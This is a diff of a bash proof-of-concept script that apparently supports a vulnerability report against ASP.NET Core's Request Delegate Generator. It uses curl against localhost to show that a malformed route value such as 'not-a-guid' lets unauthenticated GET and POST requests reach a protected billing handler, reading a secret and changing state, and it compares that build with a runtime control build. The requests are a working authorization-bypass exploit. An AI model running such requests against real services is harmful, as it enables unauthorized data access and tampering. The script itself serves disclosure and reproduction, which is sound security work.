@@ -6,43 +6,29 @@ cd "$ROOT"
 
 PROJECT=RdgFilterStatusGuard.csproj
 OUTPUT="$ROOT/evidence"
-TOOLS="$ROOT/.poc-tools"
 GENERATED_URL=http://127.0.0.1:5199
 RUNTIME_URL=http://127.0.0.1:5200
-ATTACKER_TENANT=11111111-1111-1111-1111-111111111111
 PLATFORM_TENANT=00000000-0000-0000-0000-000000000000
+API_KEY=synthetic-operator-key
 
-for command in dotnet curl node npm grep sha256sum; do
+for command in dotnet curl grep sha256sum; do
   command -v "$command" >/dev/null || {
     echo "Missing required command: $command" >&2
     exit 1
   }
 done
 
-sdk=$(dotnet --version)
-[[ "$sdk" == "11.0.101" ]] || {
-  echo "Expected .NET SDK 11.0.101; found $sdk" >&2
-  exit 1
-}
+[[ "$(dotnet --version)" == "11.0.101" ]]
+dotnet --list-runtimes | grep -q '^Microsoft.AspNetCore.App 11\.0\.1 '
 
-dotnet --list-runtimes | grep -q '^Microsoft.AspNetCore.App 11\.0\.1 ' || {
-  echo "Microsoft.AspNetCore.App runtime 11.0.1 is required." >&2
-  exit 1
-}
-
-rm -rf "$OUTPUT" "$TOOLS" "$ROOT/bin" "$ROOT/obj"
-mkdir -p "$OUTPUT" "$TOOLS"
+rm -rf "$OUTPUT" "$ROOT/bin" "$ROOT/obj"
+mkdir -p "$OUTPUT"
 dotnet --info > "$OUTPUT/dotnet-info.txt"
 
 dotnet build "$PROJECT" -c Release -p:RdgEnabled=true \
   -p:BaseIntermediateOutputPath=obj/generated/ -o bin/generated --nologo
 dotnet build "$PROJECT" -c Release -p:RdgEnabled=false \
   -p:BaseIntermediateOutputPath=obj/runtime/ -o bin/runtime --nologo
-
-npm --prefix "$TOOLS" init -y >/dev/null
-npm --prefix "$TOOLS" install --no-audit --no-fund playwright >/dev/null
-"$TOOLS/node_modules/.bin/playwright" install --with-deps chromium
-cp capture.mjs "$TOOLS/capture.mjs"
 
 server_pid=''
 stop_server() {
@@ -58,144 +44,159 @@ start_server() {
   local dll=$1
   local url=$2
   local log=$3
-
-  ASPNETCORE_URLS="$url" \
-    dotnet exec --fx-version 11.0.1 "$dll" > "$log" 2>&1 &
+  ASPNETCORE_URLS="$url" dotnet exec --fx-version 11.0.1 "$dll" >"$log" 2>&1 &
   server_pid=$!
-
   for _ in $(seq 1 60); do
-    if curl -fsS "$url/health" >/dev/null; then
-      return 0
-    fi
+    curl -fsS "$url/health" >/dev/null && return 0
     sleep 1
   done
-
   cat "$log" >&2
   return 1
 }
 
+# Generated path: direct unauthenticated access remains denied.
 start_server "$ROOT/bin/generated/RdgFilterStatusGuard.dll" \
   "$GENERATED_URL" "$OUTPUT/generated-server.log"
 
-curl -sS -D "$OUTPUT/preauth-headers.txt" -o /dev/null \
-  "$GENERATED_URL/accounts/not-a-guid/billing"
-grep -Eq '^HTTP/.* 302' "$OUTPUT/preauth-headers.txt"
-
-curl -sS -L -c "$OUTPUT/generated-cookie.jar" -b "$OUTPUT/generated-cookie.jar" \
-  "$GENERATED_URL/login?returnUrl=%2Fworkspace" \
-  -o "$OUTPUT/generated-workspace.html"
-
-direct_code=$(curl -sS -b "$OUTPUT/generated-cookie.jar" \
-  -D "$OUTPUT/generated-direct-platform-headers.txt" \
-  -o "$OUTPUT/generated-direct-platform.html" \
-  -w '%{http_code}' \
+direct_code=$(curl -sS \
+  -o "$OUTPUT/generated-direct-no-key.json" -w '%{http_code}' \
   "$GENERATED_URL/accounts/$PLATFORM_TENANT/billing")
 [[ "$direct_code" == "403" ]]
-grep -F 'This account is not available' "$OUTPUT/generated-direct-platform.html" >/dev/null
-! grep -F 'Quarterly margin adjustment' "$OUTPUT/generated-direct-platform.html" >/dev/null
+! grep -F 'OpsVault#8472' "$OUTPUT/generated-direct-no-key.json" >/dev/null
 
-malformed_code=$(curl -sS -b "$OUTPUT/generated-cookie.jar" \
-  -D "$OUTPUT/generated-malformed-headers.txt" \
-  -o "$OUTPUT/generated-malformed.html" \
-  -w '%{http_code}' \
+# Positive control: the real operator key reaches the protected record.
+positive_code=$(curl -sS \
+  -H "X-Operator-Key: $API_KEY" \
+  -o "$OUTPUT/generated-positive.json" -w '%{http_code}' \
+  "$GENERATED_URL/accounts/$PLATFORM_TENANT/billing")
+[[ "$positive_code" == "200" ]]
+grep -F 'OpsVault#8472' "$OUTPUT/generated-positive.json" >/dev/null
+
+# Unauthenticated malformed input: binding failure is remapped to 403 and
+# affected generated code invokes the protected handler with Guid.Empty.
+malformed_get_code=$(curl -sS \
+  -o "$OUTPUT/generated-malformed-get.json" -w '%{http_code}' \
   "$GENERATED_URL/accounts/not-a-guid/billing")
-[[ "$malformed_code" == "403" ]]
-grep -F 'Platform Operations' "$OUTPUT/generated-malformed.html" >/dev/null
-grep -F 'Quarterly margin adjustment — confidential' \
-  "$OUTPUT/generated-malformed.html" >/dev/null
+grep -F 'OpsVault#8472' "$OUTPUT/generated-malformed-get.json" >/dev/null
 
-(
-  cd "$TOOLS"
-  OUTPUT_DIR="$OUTPUT" BASE_URL="$GENERATED_URL" node capture.mjs
-)
+malformed_post_code=$(curl -sS -X POST \
+  -H 'Content-Type: application/x-www-form-urlencoded' \
+  --data 'status=Unauthenticated+change' \
+  -o "$OUTPUT/generated-malformed-post.json" -w '%{http_code}' \
+  "$GENERATED_URL/accounts/not-a-guid/billing/status")
+grep -F 'OpsVault#8472' "$OUTPUT/generated-malformed-post.json" >/dev/null
+grep -F 'Unauthenticated change' "$OUTPUT/generated-malformed-post.json" >/dev/null
+
+state_code=$(curl -sS \
+  -H "X-Operator-Key: $API_KEY" \
+  -o "$OUTPUT/generated-state.json" -w '%{http_code}' \
+  "$GENERATED_URL/accounts/$PLATFORM_TENANT/billing")
+[[ "$state_code" == "200" ]]
+grep -F 'Unauthenticated change' "$OUTPUT/generated-state.json" >/dev/null
 
 stop_server
 
-grep -F 'TENANT_DENY mode=generated' "$OUTPUT/generated-server.log" >/dev/null
+grep -F 'API_KEY_DENY mode=generated' "$OUTPUT/generated-server.log" >/dev/null
 grep -F 'BINDING_FAILURE_REMAP mode=generated' "$OUTPUT/generated-server.log" >/dev/null
-grep -F 'BILLING_READ mode=generated' "$OUTPUT/generated-server.log" >/dev/null
-grep -F 'BILLING_WRITE mode=generated' "$OUTPUT/generated-server.log" >/dev/null
+grep -F 'BILLING_READ mode=generated tenant=00000000-0000-0000-0000-000000000000' \
+  "$OUTPUT/generated-server.log" >/dev/null
+grep -F 'BILLING_WRITE mode=generated tenant=00000000-0000-0000-0000-000000000000 status=Unauthenticated change' \
+  "$OUTPUT/generated-server.log" >/dev/null
 
+# Matched runtime RequestDelegateFactory control.
 start_server "$ROOT/bin/runtime/RdgFilterStatusGuard.dll" \
   "$RUNTIME_URL" "$OUTPUT/runtime-server.log"
 
-curl -sS -L -c "$OUTPUT/runtime-cookie.jar" -b "$OUTPUT/runtime-cookie.jar" \
-  "$RUNTIME_URL/login?returnUrl=%2Fworkspace" \
-  -o "$OUTPUT/runtime-workspace.html"
+runtime_direct_code=$(curl -sS \
+  -o "$OUTPUT/runtime-direct-no-key.json" -w '%{http_code}' \
+  "$RUNTIME_URL/accounts/$PLATFORM_TENANT/billing")
+[[ "$runtime_direct_code" == "403" ]]
 
-valid_code=$(curl -sS -b "$OUTPUT/runtime-cookie.jar" \
-  -o "$OUTPUT/runtime-valid-own.html" -w '%{http_code}' \
-  "$RUNTIME_URL/accounts/$ATTACKER_TENANT/billing")
-[[ "$valid_code" == "200" ]]
-grep -F 'External Services' "$OUTPUT/runtime-valid-own.html" >/dev/null
+runtime_positive_code=$(curl -sS \
+  -H "X-Operator-Key: $API_KEY" \
+  -o "$OUTPUT/runtime-positive.json" -w '%{http_code}' \
+  "$RUNTIME_URL/accounts/$PLATFORM_TENANT/billing")
+[[ "$runtime_positive_code" == "200" ]]
+grep -F 'OpsVault#8472' "$OUTPUT/runtime-positive.json" >/dev/null
 
-runtime_code=$(curl -sS -b "$OUTPUT/runtime-cookie.jar" \
-  -D "$OUTPUT/runtime-malformed-headers.txt" \
-  -o "$OUTPUT/runtime-malformed.html" \
-  -w '%{http_code}' \
+runtime_malformed_get_code=$(curl -sS \
+  -o "$OUTPUT/runtime-malformed-get.json" -w '%{http_code}' \
   "$RUNTIME_URL/accounts/not-a-guid/billing")
-[[ "$runtime_code" == "403" ]]
-! grep -F 'Platform Operations' "$OUTPUT/runtime-malformed.html" >/dev/null
-! grep -F 'Quarterly margin adjustment' "$OUTPUT/runtime-malformed.html" >/dev/null
+[[ "$runtime_malformed_get_code" == "403" ]]
+! grep -F 'OpsVault#8472' "$OUTPUT/runtime-malformed-get.json" >/dev/null
+
+runtime_malformed_post_code=$(curl -sS -X POST \
+  -H 'Content-Type: application/x-www-form-urlencoded' \
+  --data 'status=Unauthenticated+change' \
+  -o "$OUTPUT/runtime-malformed-post.json" -w '%{http_code}' \
+  "$RUNTIME_URL/accounts/not-a-guid/billing/status")
+[[ "$runtime_malformed_post_code" == "403" ]]
+! grep -F 'OpsVault#8472' "$OUTPUT/runtime-malformed-post.json" >/dev/null
+
+runtime_state_code=$(curl -sS \
+  -H "X-Operator-Key: $API_KEY" \
+  -o "$OUTPUT/runtime-state.json" -w '%{http_code}' \
+  "$RUNTIME_URL/accounts/$PLATFORM_TENANT/billing")
+[[ "$runtime_state_code" == "200" ]]
+grep -F '"Status":"Active"' "$OUTPUT/runtime-state.json" >/dev/null
+! grep -F 'Unauthenticated change' "$OUTPUT/runtime-state.json" >/dev/null
 
 stop_server
 
 grep -F 'BINDING_FAILURE_REMAP mode=runtime' "$OUTPUT/runtime-server.log" >/dev/null
-if grep -F 'BILLING_READ mode=runtime' "$OUTPUT/runtime-server.log" \
-    | grep -F "tenant=$PLATFORM_TENANT" >/dev/null; then
-  echo "Runtime control unexpectedly invoked the handler with Guid.Empty." >&2
+if grep -F 'BILLING_READ mode=runtime tenant=00000000-0000-0000-0000-000000000000' \
+    "$OUTPUT/runtime-server.log" | tail -n +2 | grep . >/dev/null; then
+  echo "Runtime control unexpectedly invoked the protected handler after malformed binding." >&2
+  exit 1
+fi
+if grep -F 'BILLING_WRITE mode=runtime' "$OUTPUT/runtime-server.log" >/dev/null; then
+  echo "Runtime control unexpectedly invoked the protected write handler." >&2
   exit 1
 fi
 
 {
-  echo "EVIDENCE_STATUS=FINAL_REPLAY_PASS"
-  echo "TARGET_SDK=11.0.101"
-  echo "TARGET_RUNTIME=Microsoft.AspNetCore.App 11.0.1"
-  echo "SOURCE_TAG=v11.0.1"
-  echo "SOURCE_COMMIT=eaa350d1b3433cb72cdc1c80529274914e73374e"
+  echo 'EVIDENCE_STATUS=PRN_UPLIFT_REPLAY_PASS'
+  echo 'TARGET_SDK=11.0.101'
+  echo 'TARGET_RUNTIME=Microsoft.AspNetCore.App 11.0.1'
+  echo 'SOURCE_TAG=v11.0.1'
+  echo 'SOURCE_COMMIT=eaa350d1b3433cb72cdc1c80529274914e73374e'
   echo "WORKFLOW_COMMIT=${GITHUB_SHA:-local}"
   echo
-  echo "=== GENERATED SECURITY EVENTS ==="
-  grep -E 'TENANT_DENY|BINDING_FAILURE_REMAP|BILLING_READ|BILLING_WRITE' \
+  echo 'ATTACKER_PRIVILEGES=NONE'
+  echo 'USER_INTERACTION=NONE'
+  echo 'SECURITY_BOUNDARY=operator API key'
+  echo "generated_direct_no_key=$direct_code"
+  echo "generated_positive_with_key=$positive_code"
+  echo "generated_malformed_get=$malformed_get_code"
+  echo "generated_malformed_post=$malformed_post_code"
+  echo "generated_final_state=$state_code"
+  echo "runtime_direct_no_key=$runtime_direct_code"
+  echo "runtime_positive_with_key=$runtime_positive_code"
+  echo "runtime_malformed_get=$runtime_malformed_get_code"
+  echo "runtime_malformed_post=$runtime_malformed_post_code"
+  echo "runtime_final_state=$runtime_state_code"
+  echo
+  echo '=== GENERATED EVENTS ==='
+  grep -E 'API_KEY_|BINDING_FAILURE_REMAP|BILLING_READ|BILLING_WRITE' \
     "$OUTPUT/generated-server.log"
   echo
-  echo "=== RUNTIME CONTROL EVENTS ==="
-  grep -E 'TENANT_DENY|BINDING_FAILURE_REMAP|BILLING_READ|BILLING_WRITE' \
+  echo '=== RUNTIME EVENTS ==='
+  grep -E 'API_KEY_|BINDING_FAILURE_REMAP|BILLING_READ|BILLING_WRITE' \
     "$OUTPUT/runtime-server.log" || true
-  echo
-  echo "=== HTTP CONTROLS ==="
-  echo "preauth=302"
-  echo "generated_direct_valid_platform=$direct_code"
-  echo "generated_malformed=$malformed_code"
-  echo "runtime_valid_own=$valid_code"
-  echo "runtime_malformed=$runtime_code"
-  echo
-  echo "=== SCREENSHOT CAPTURE ==="
-  echo "browser=Playwright Chromium"
-  echo "viewport=1440x900"
-  echo "context=fresh single uninterrupted browser context"
-  echo "capture_api=page.screenshot(fullPage=true)"
-  echo "image_processing=none"
-  echo "overlays=none"
-  echo "annotations=none"
-  echo "cropping=none"
-  echo "compositing=none"
-  echo "helper_labels=none"
-} > "$OUTPUT/runtime-evidence.txt"
+} > "$OUTPUT/prn-uplift-evidence.txt"
 
-cp "$PROJECT" Program.cs run-poc.sh capture.mjs global.json "$OUTPUT/"
+cp "$PROJECT" Program.cs run-poc.sh global.json "$OUTPUT/"
 (
   cd "$OUTPUT"
   sha256sum \
-    "$PROJECT" Program.cs run-poc.sh capture.mjs global.json \
-    01-start.png 02-exploit.png 03-result.png \
-    dotnet-info.txt generated-server.log runtime-server.log \
-    generated-direct-platform.html generated-malformed.html \
-    runtime-valid-own.html runtime-malformed.html runtime-evidence.txt \
-    | sort > SHA256SUMS
+    "$PROJECT" Program.cs run-poc.sh global.json \
+    generated-server.log runtime-server.log \
+    generated-direct-no-key.json generated-positive.json \
+    generated-malformed-get.json generated-malformed-post.json generated-state.json \
+    runtime-direct-no-key.json runtime-positive.json \
+    runtime-malformed-get.json runtime-malformed-post.json runtime-state.json \
+    prn-uplift-evidence.txt | sort > SHA256SUMS
 )
 
-printf '\nReproduction passed.\n'
-printf 'Raw attacker-view screenshots:\n'
-printf '  %s\n' "$OUTPUT/01-start.png" "$OUTPUT/02-exploit.png" "$OUTPUT/03-result.png"
-printf 'Runtime evidence: %s\n' "$OUTPUT/runtime-evidence.txt"
+printf '\nUnauthenticated RDG status-remap uplift reproduction passed.\n'
+cat "$OUTPUT/prn-uplift-evidence.txt"
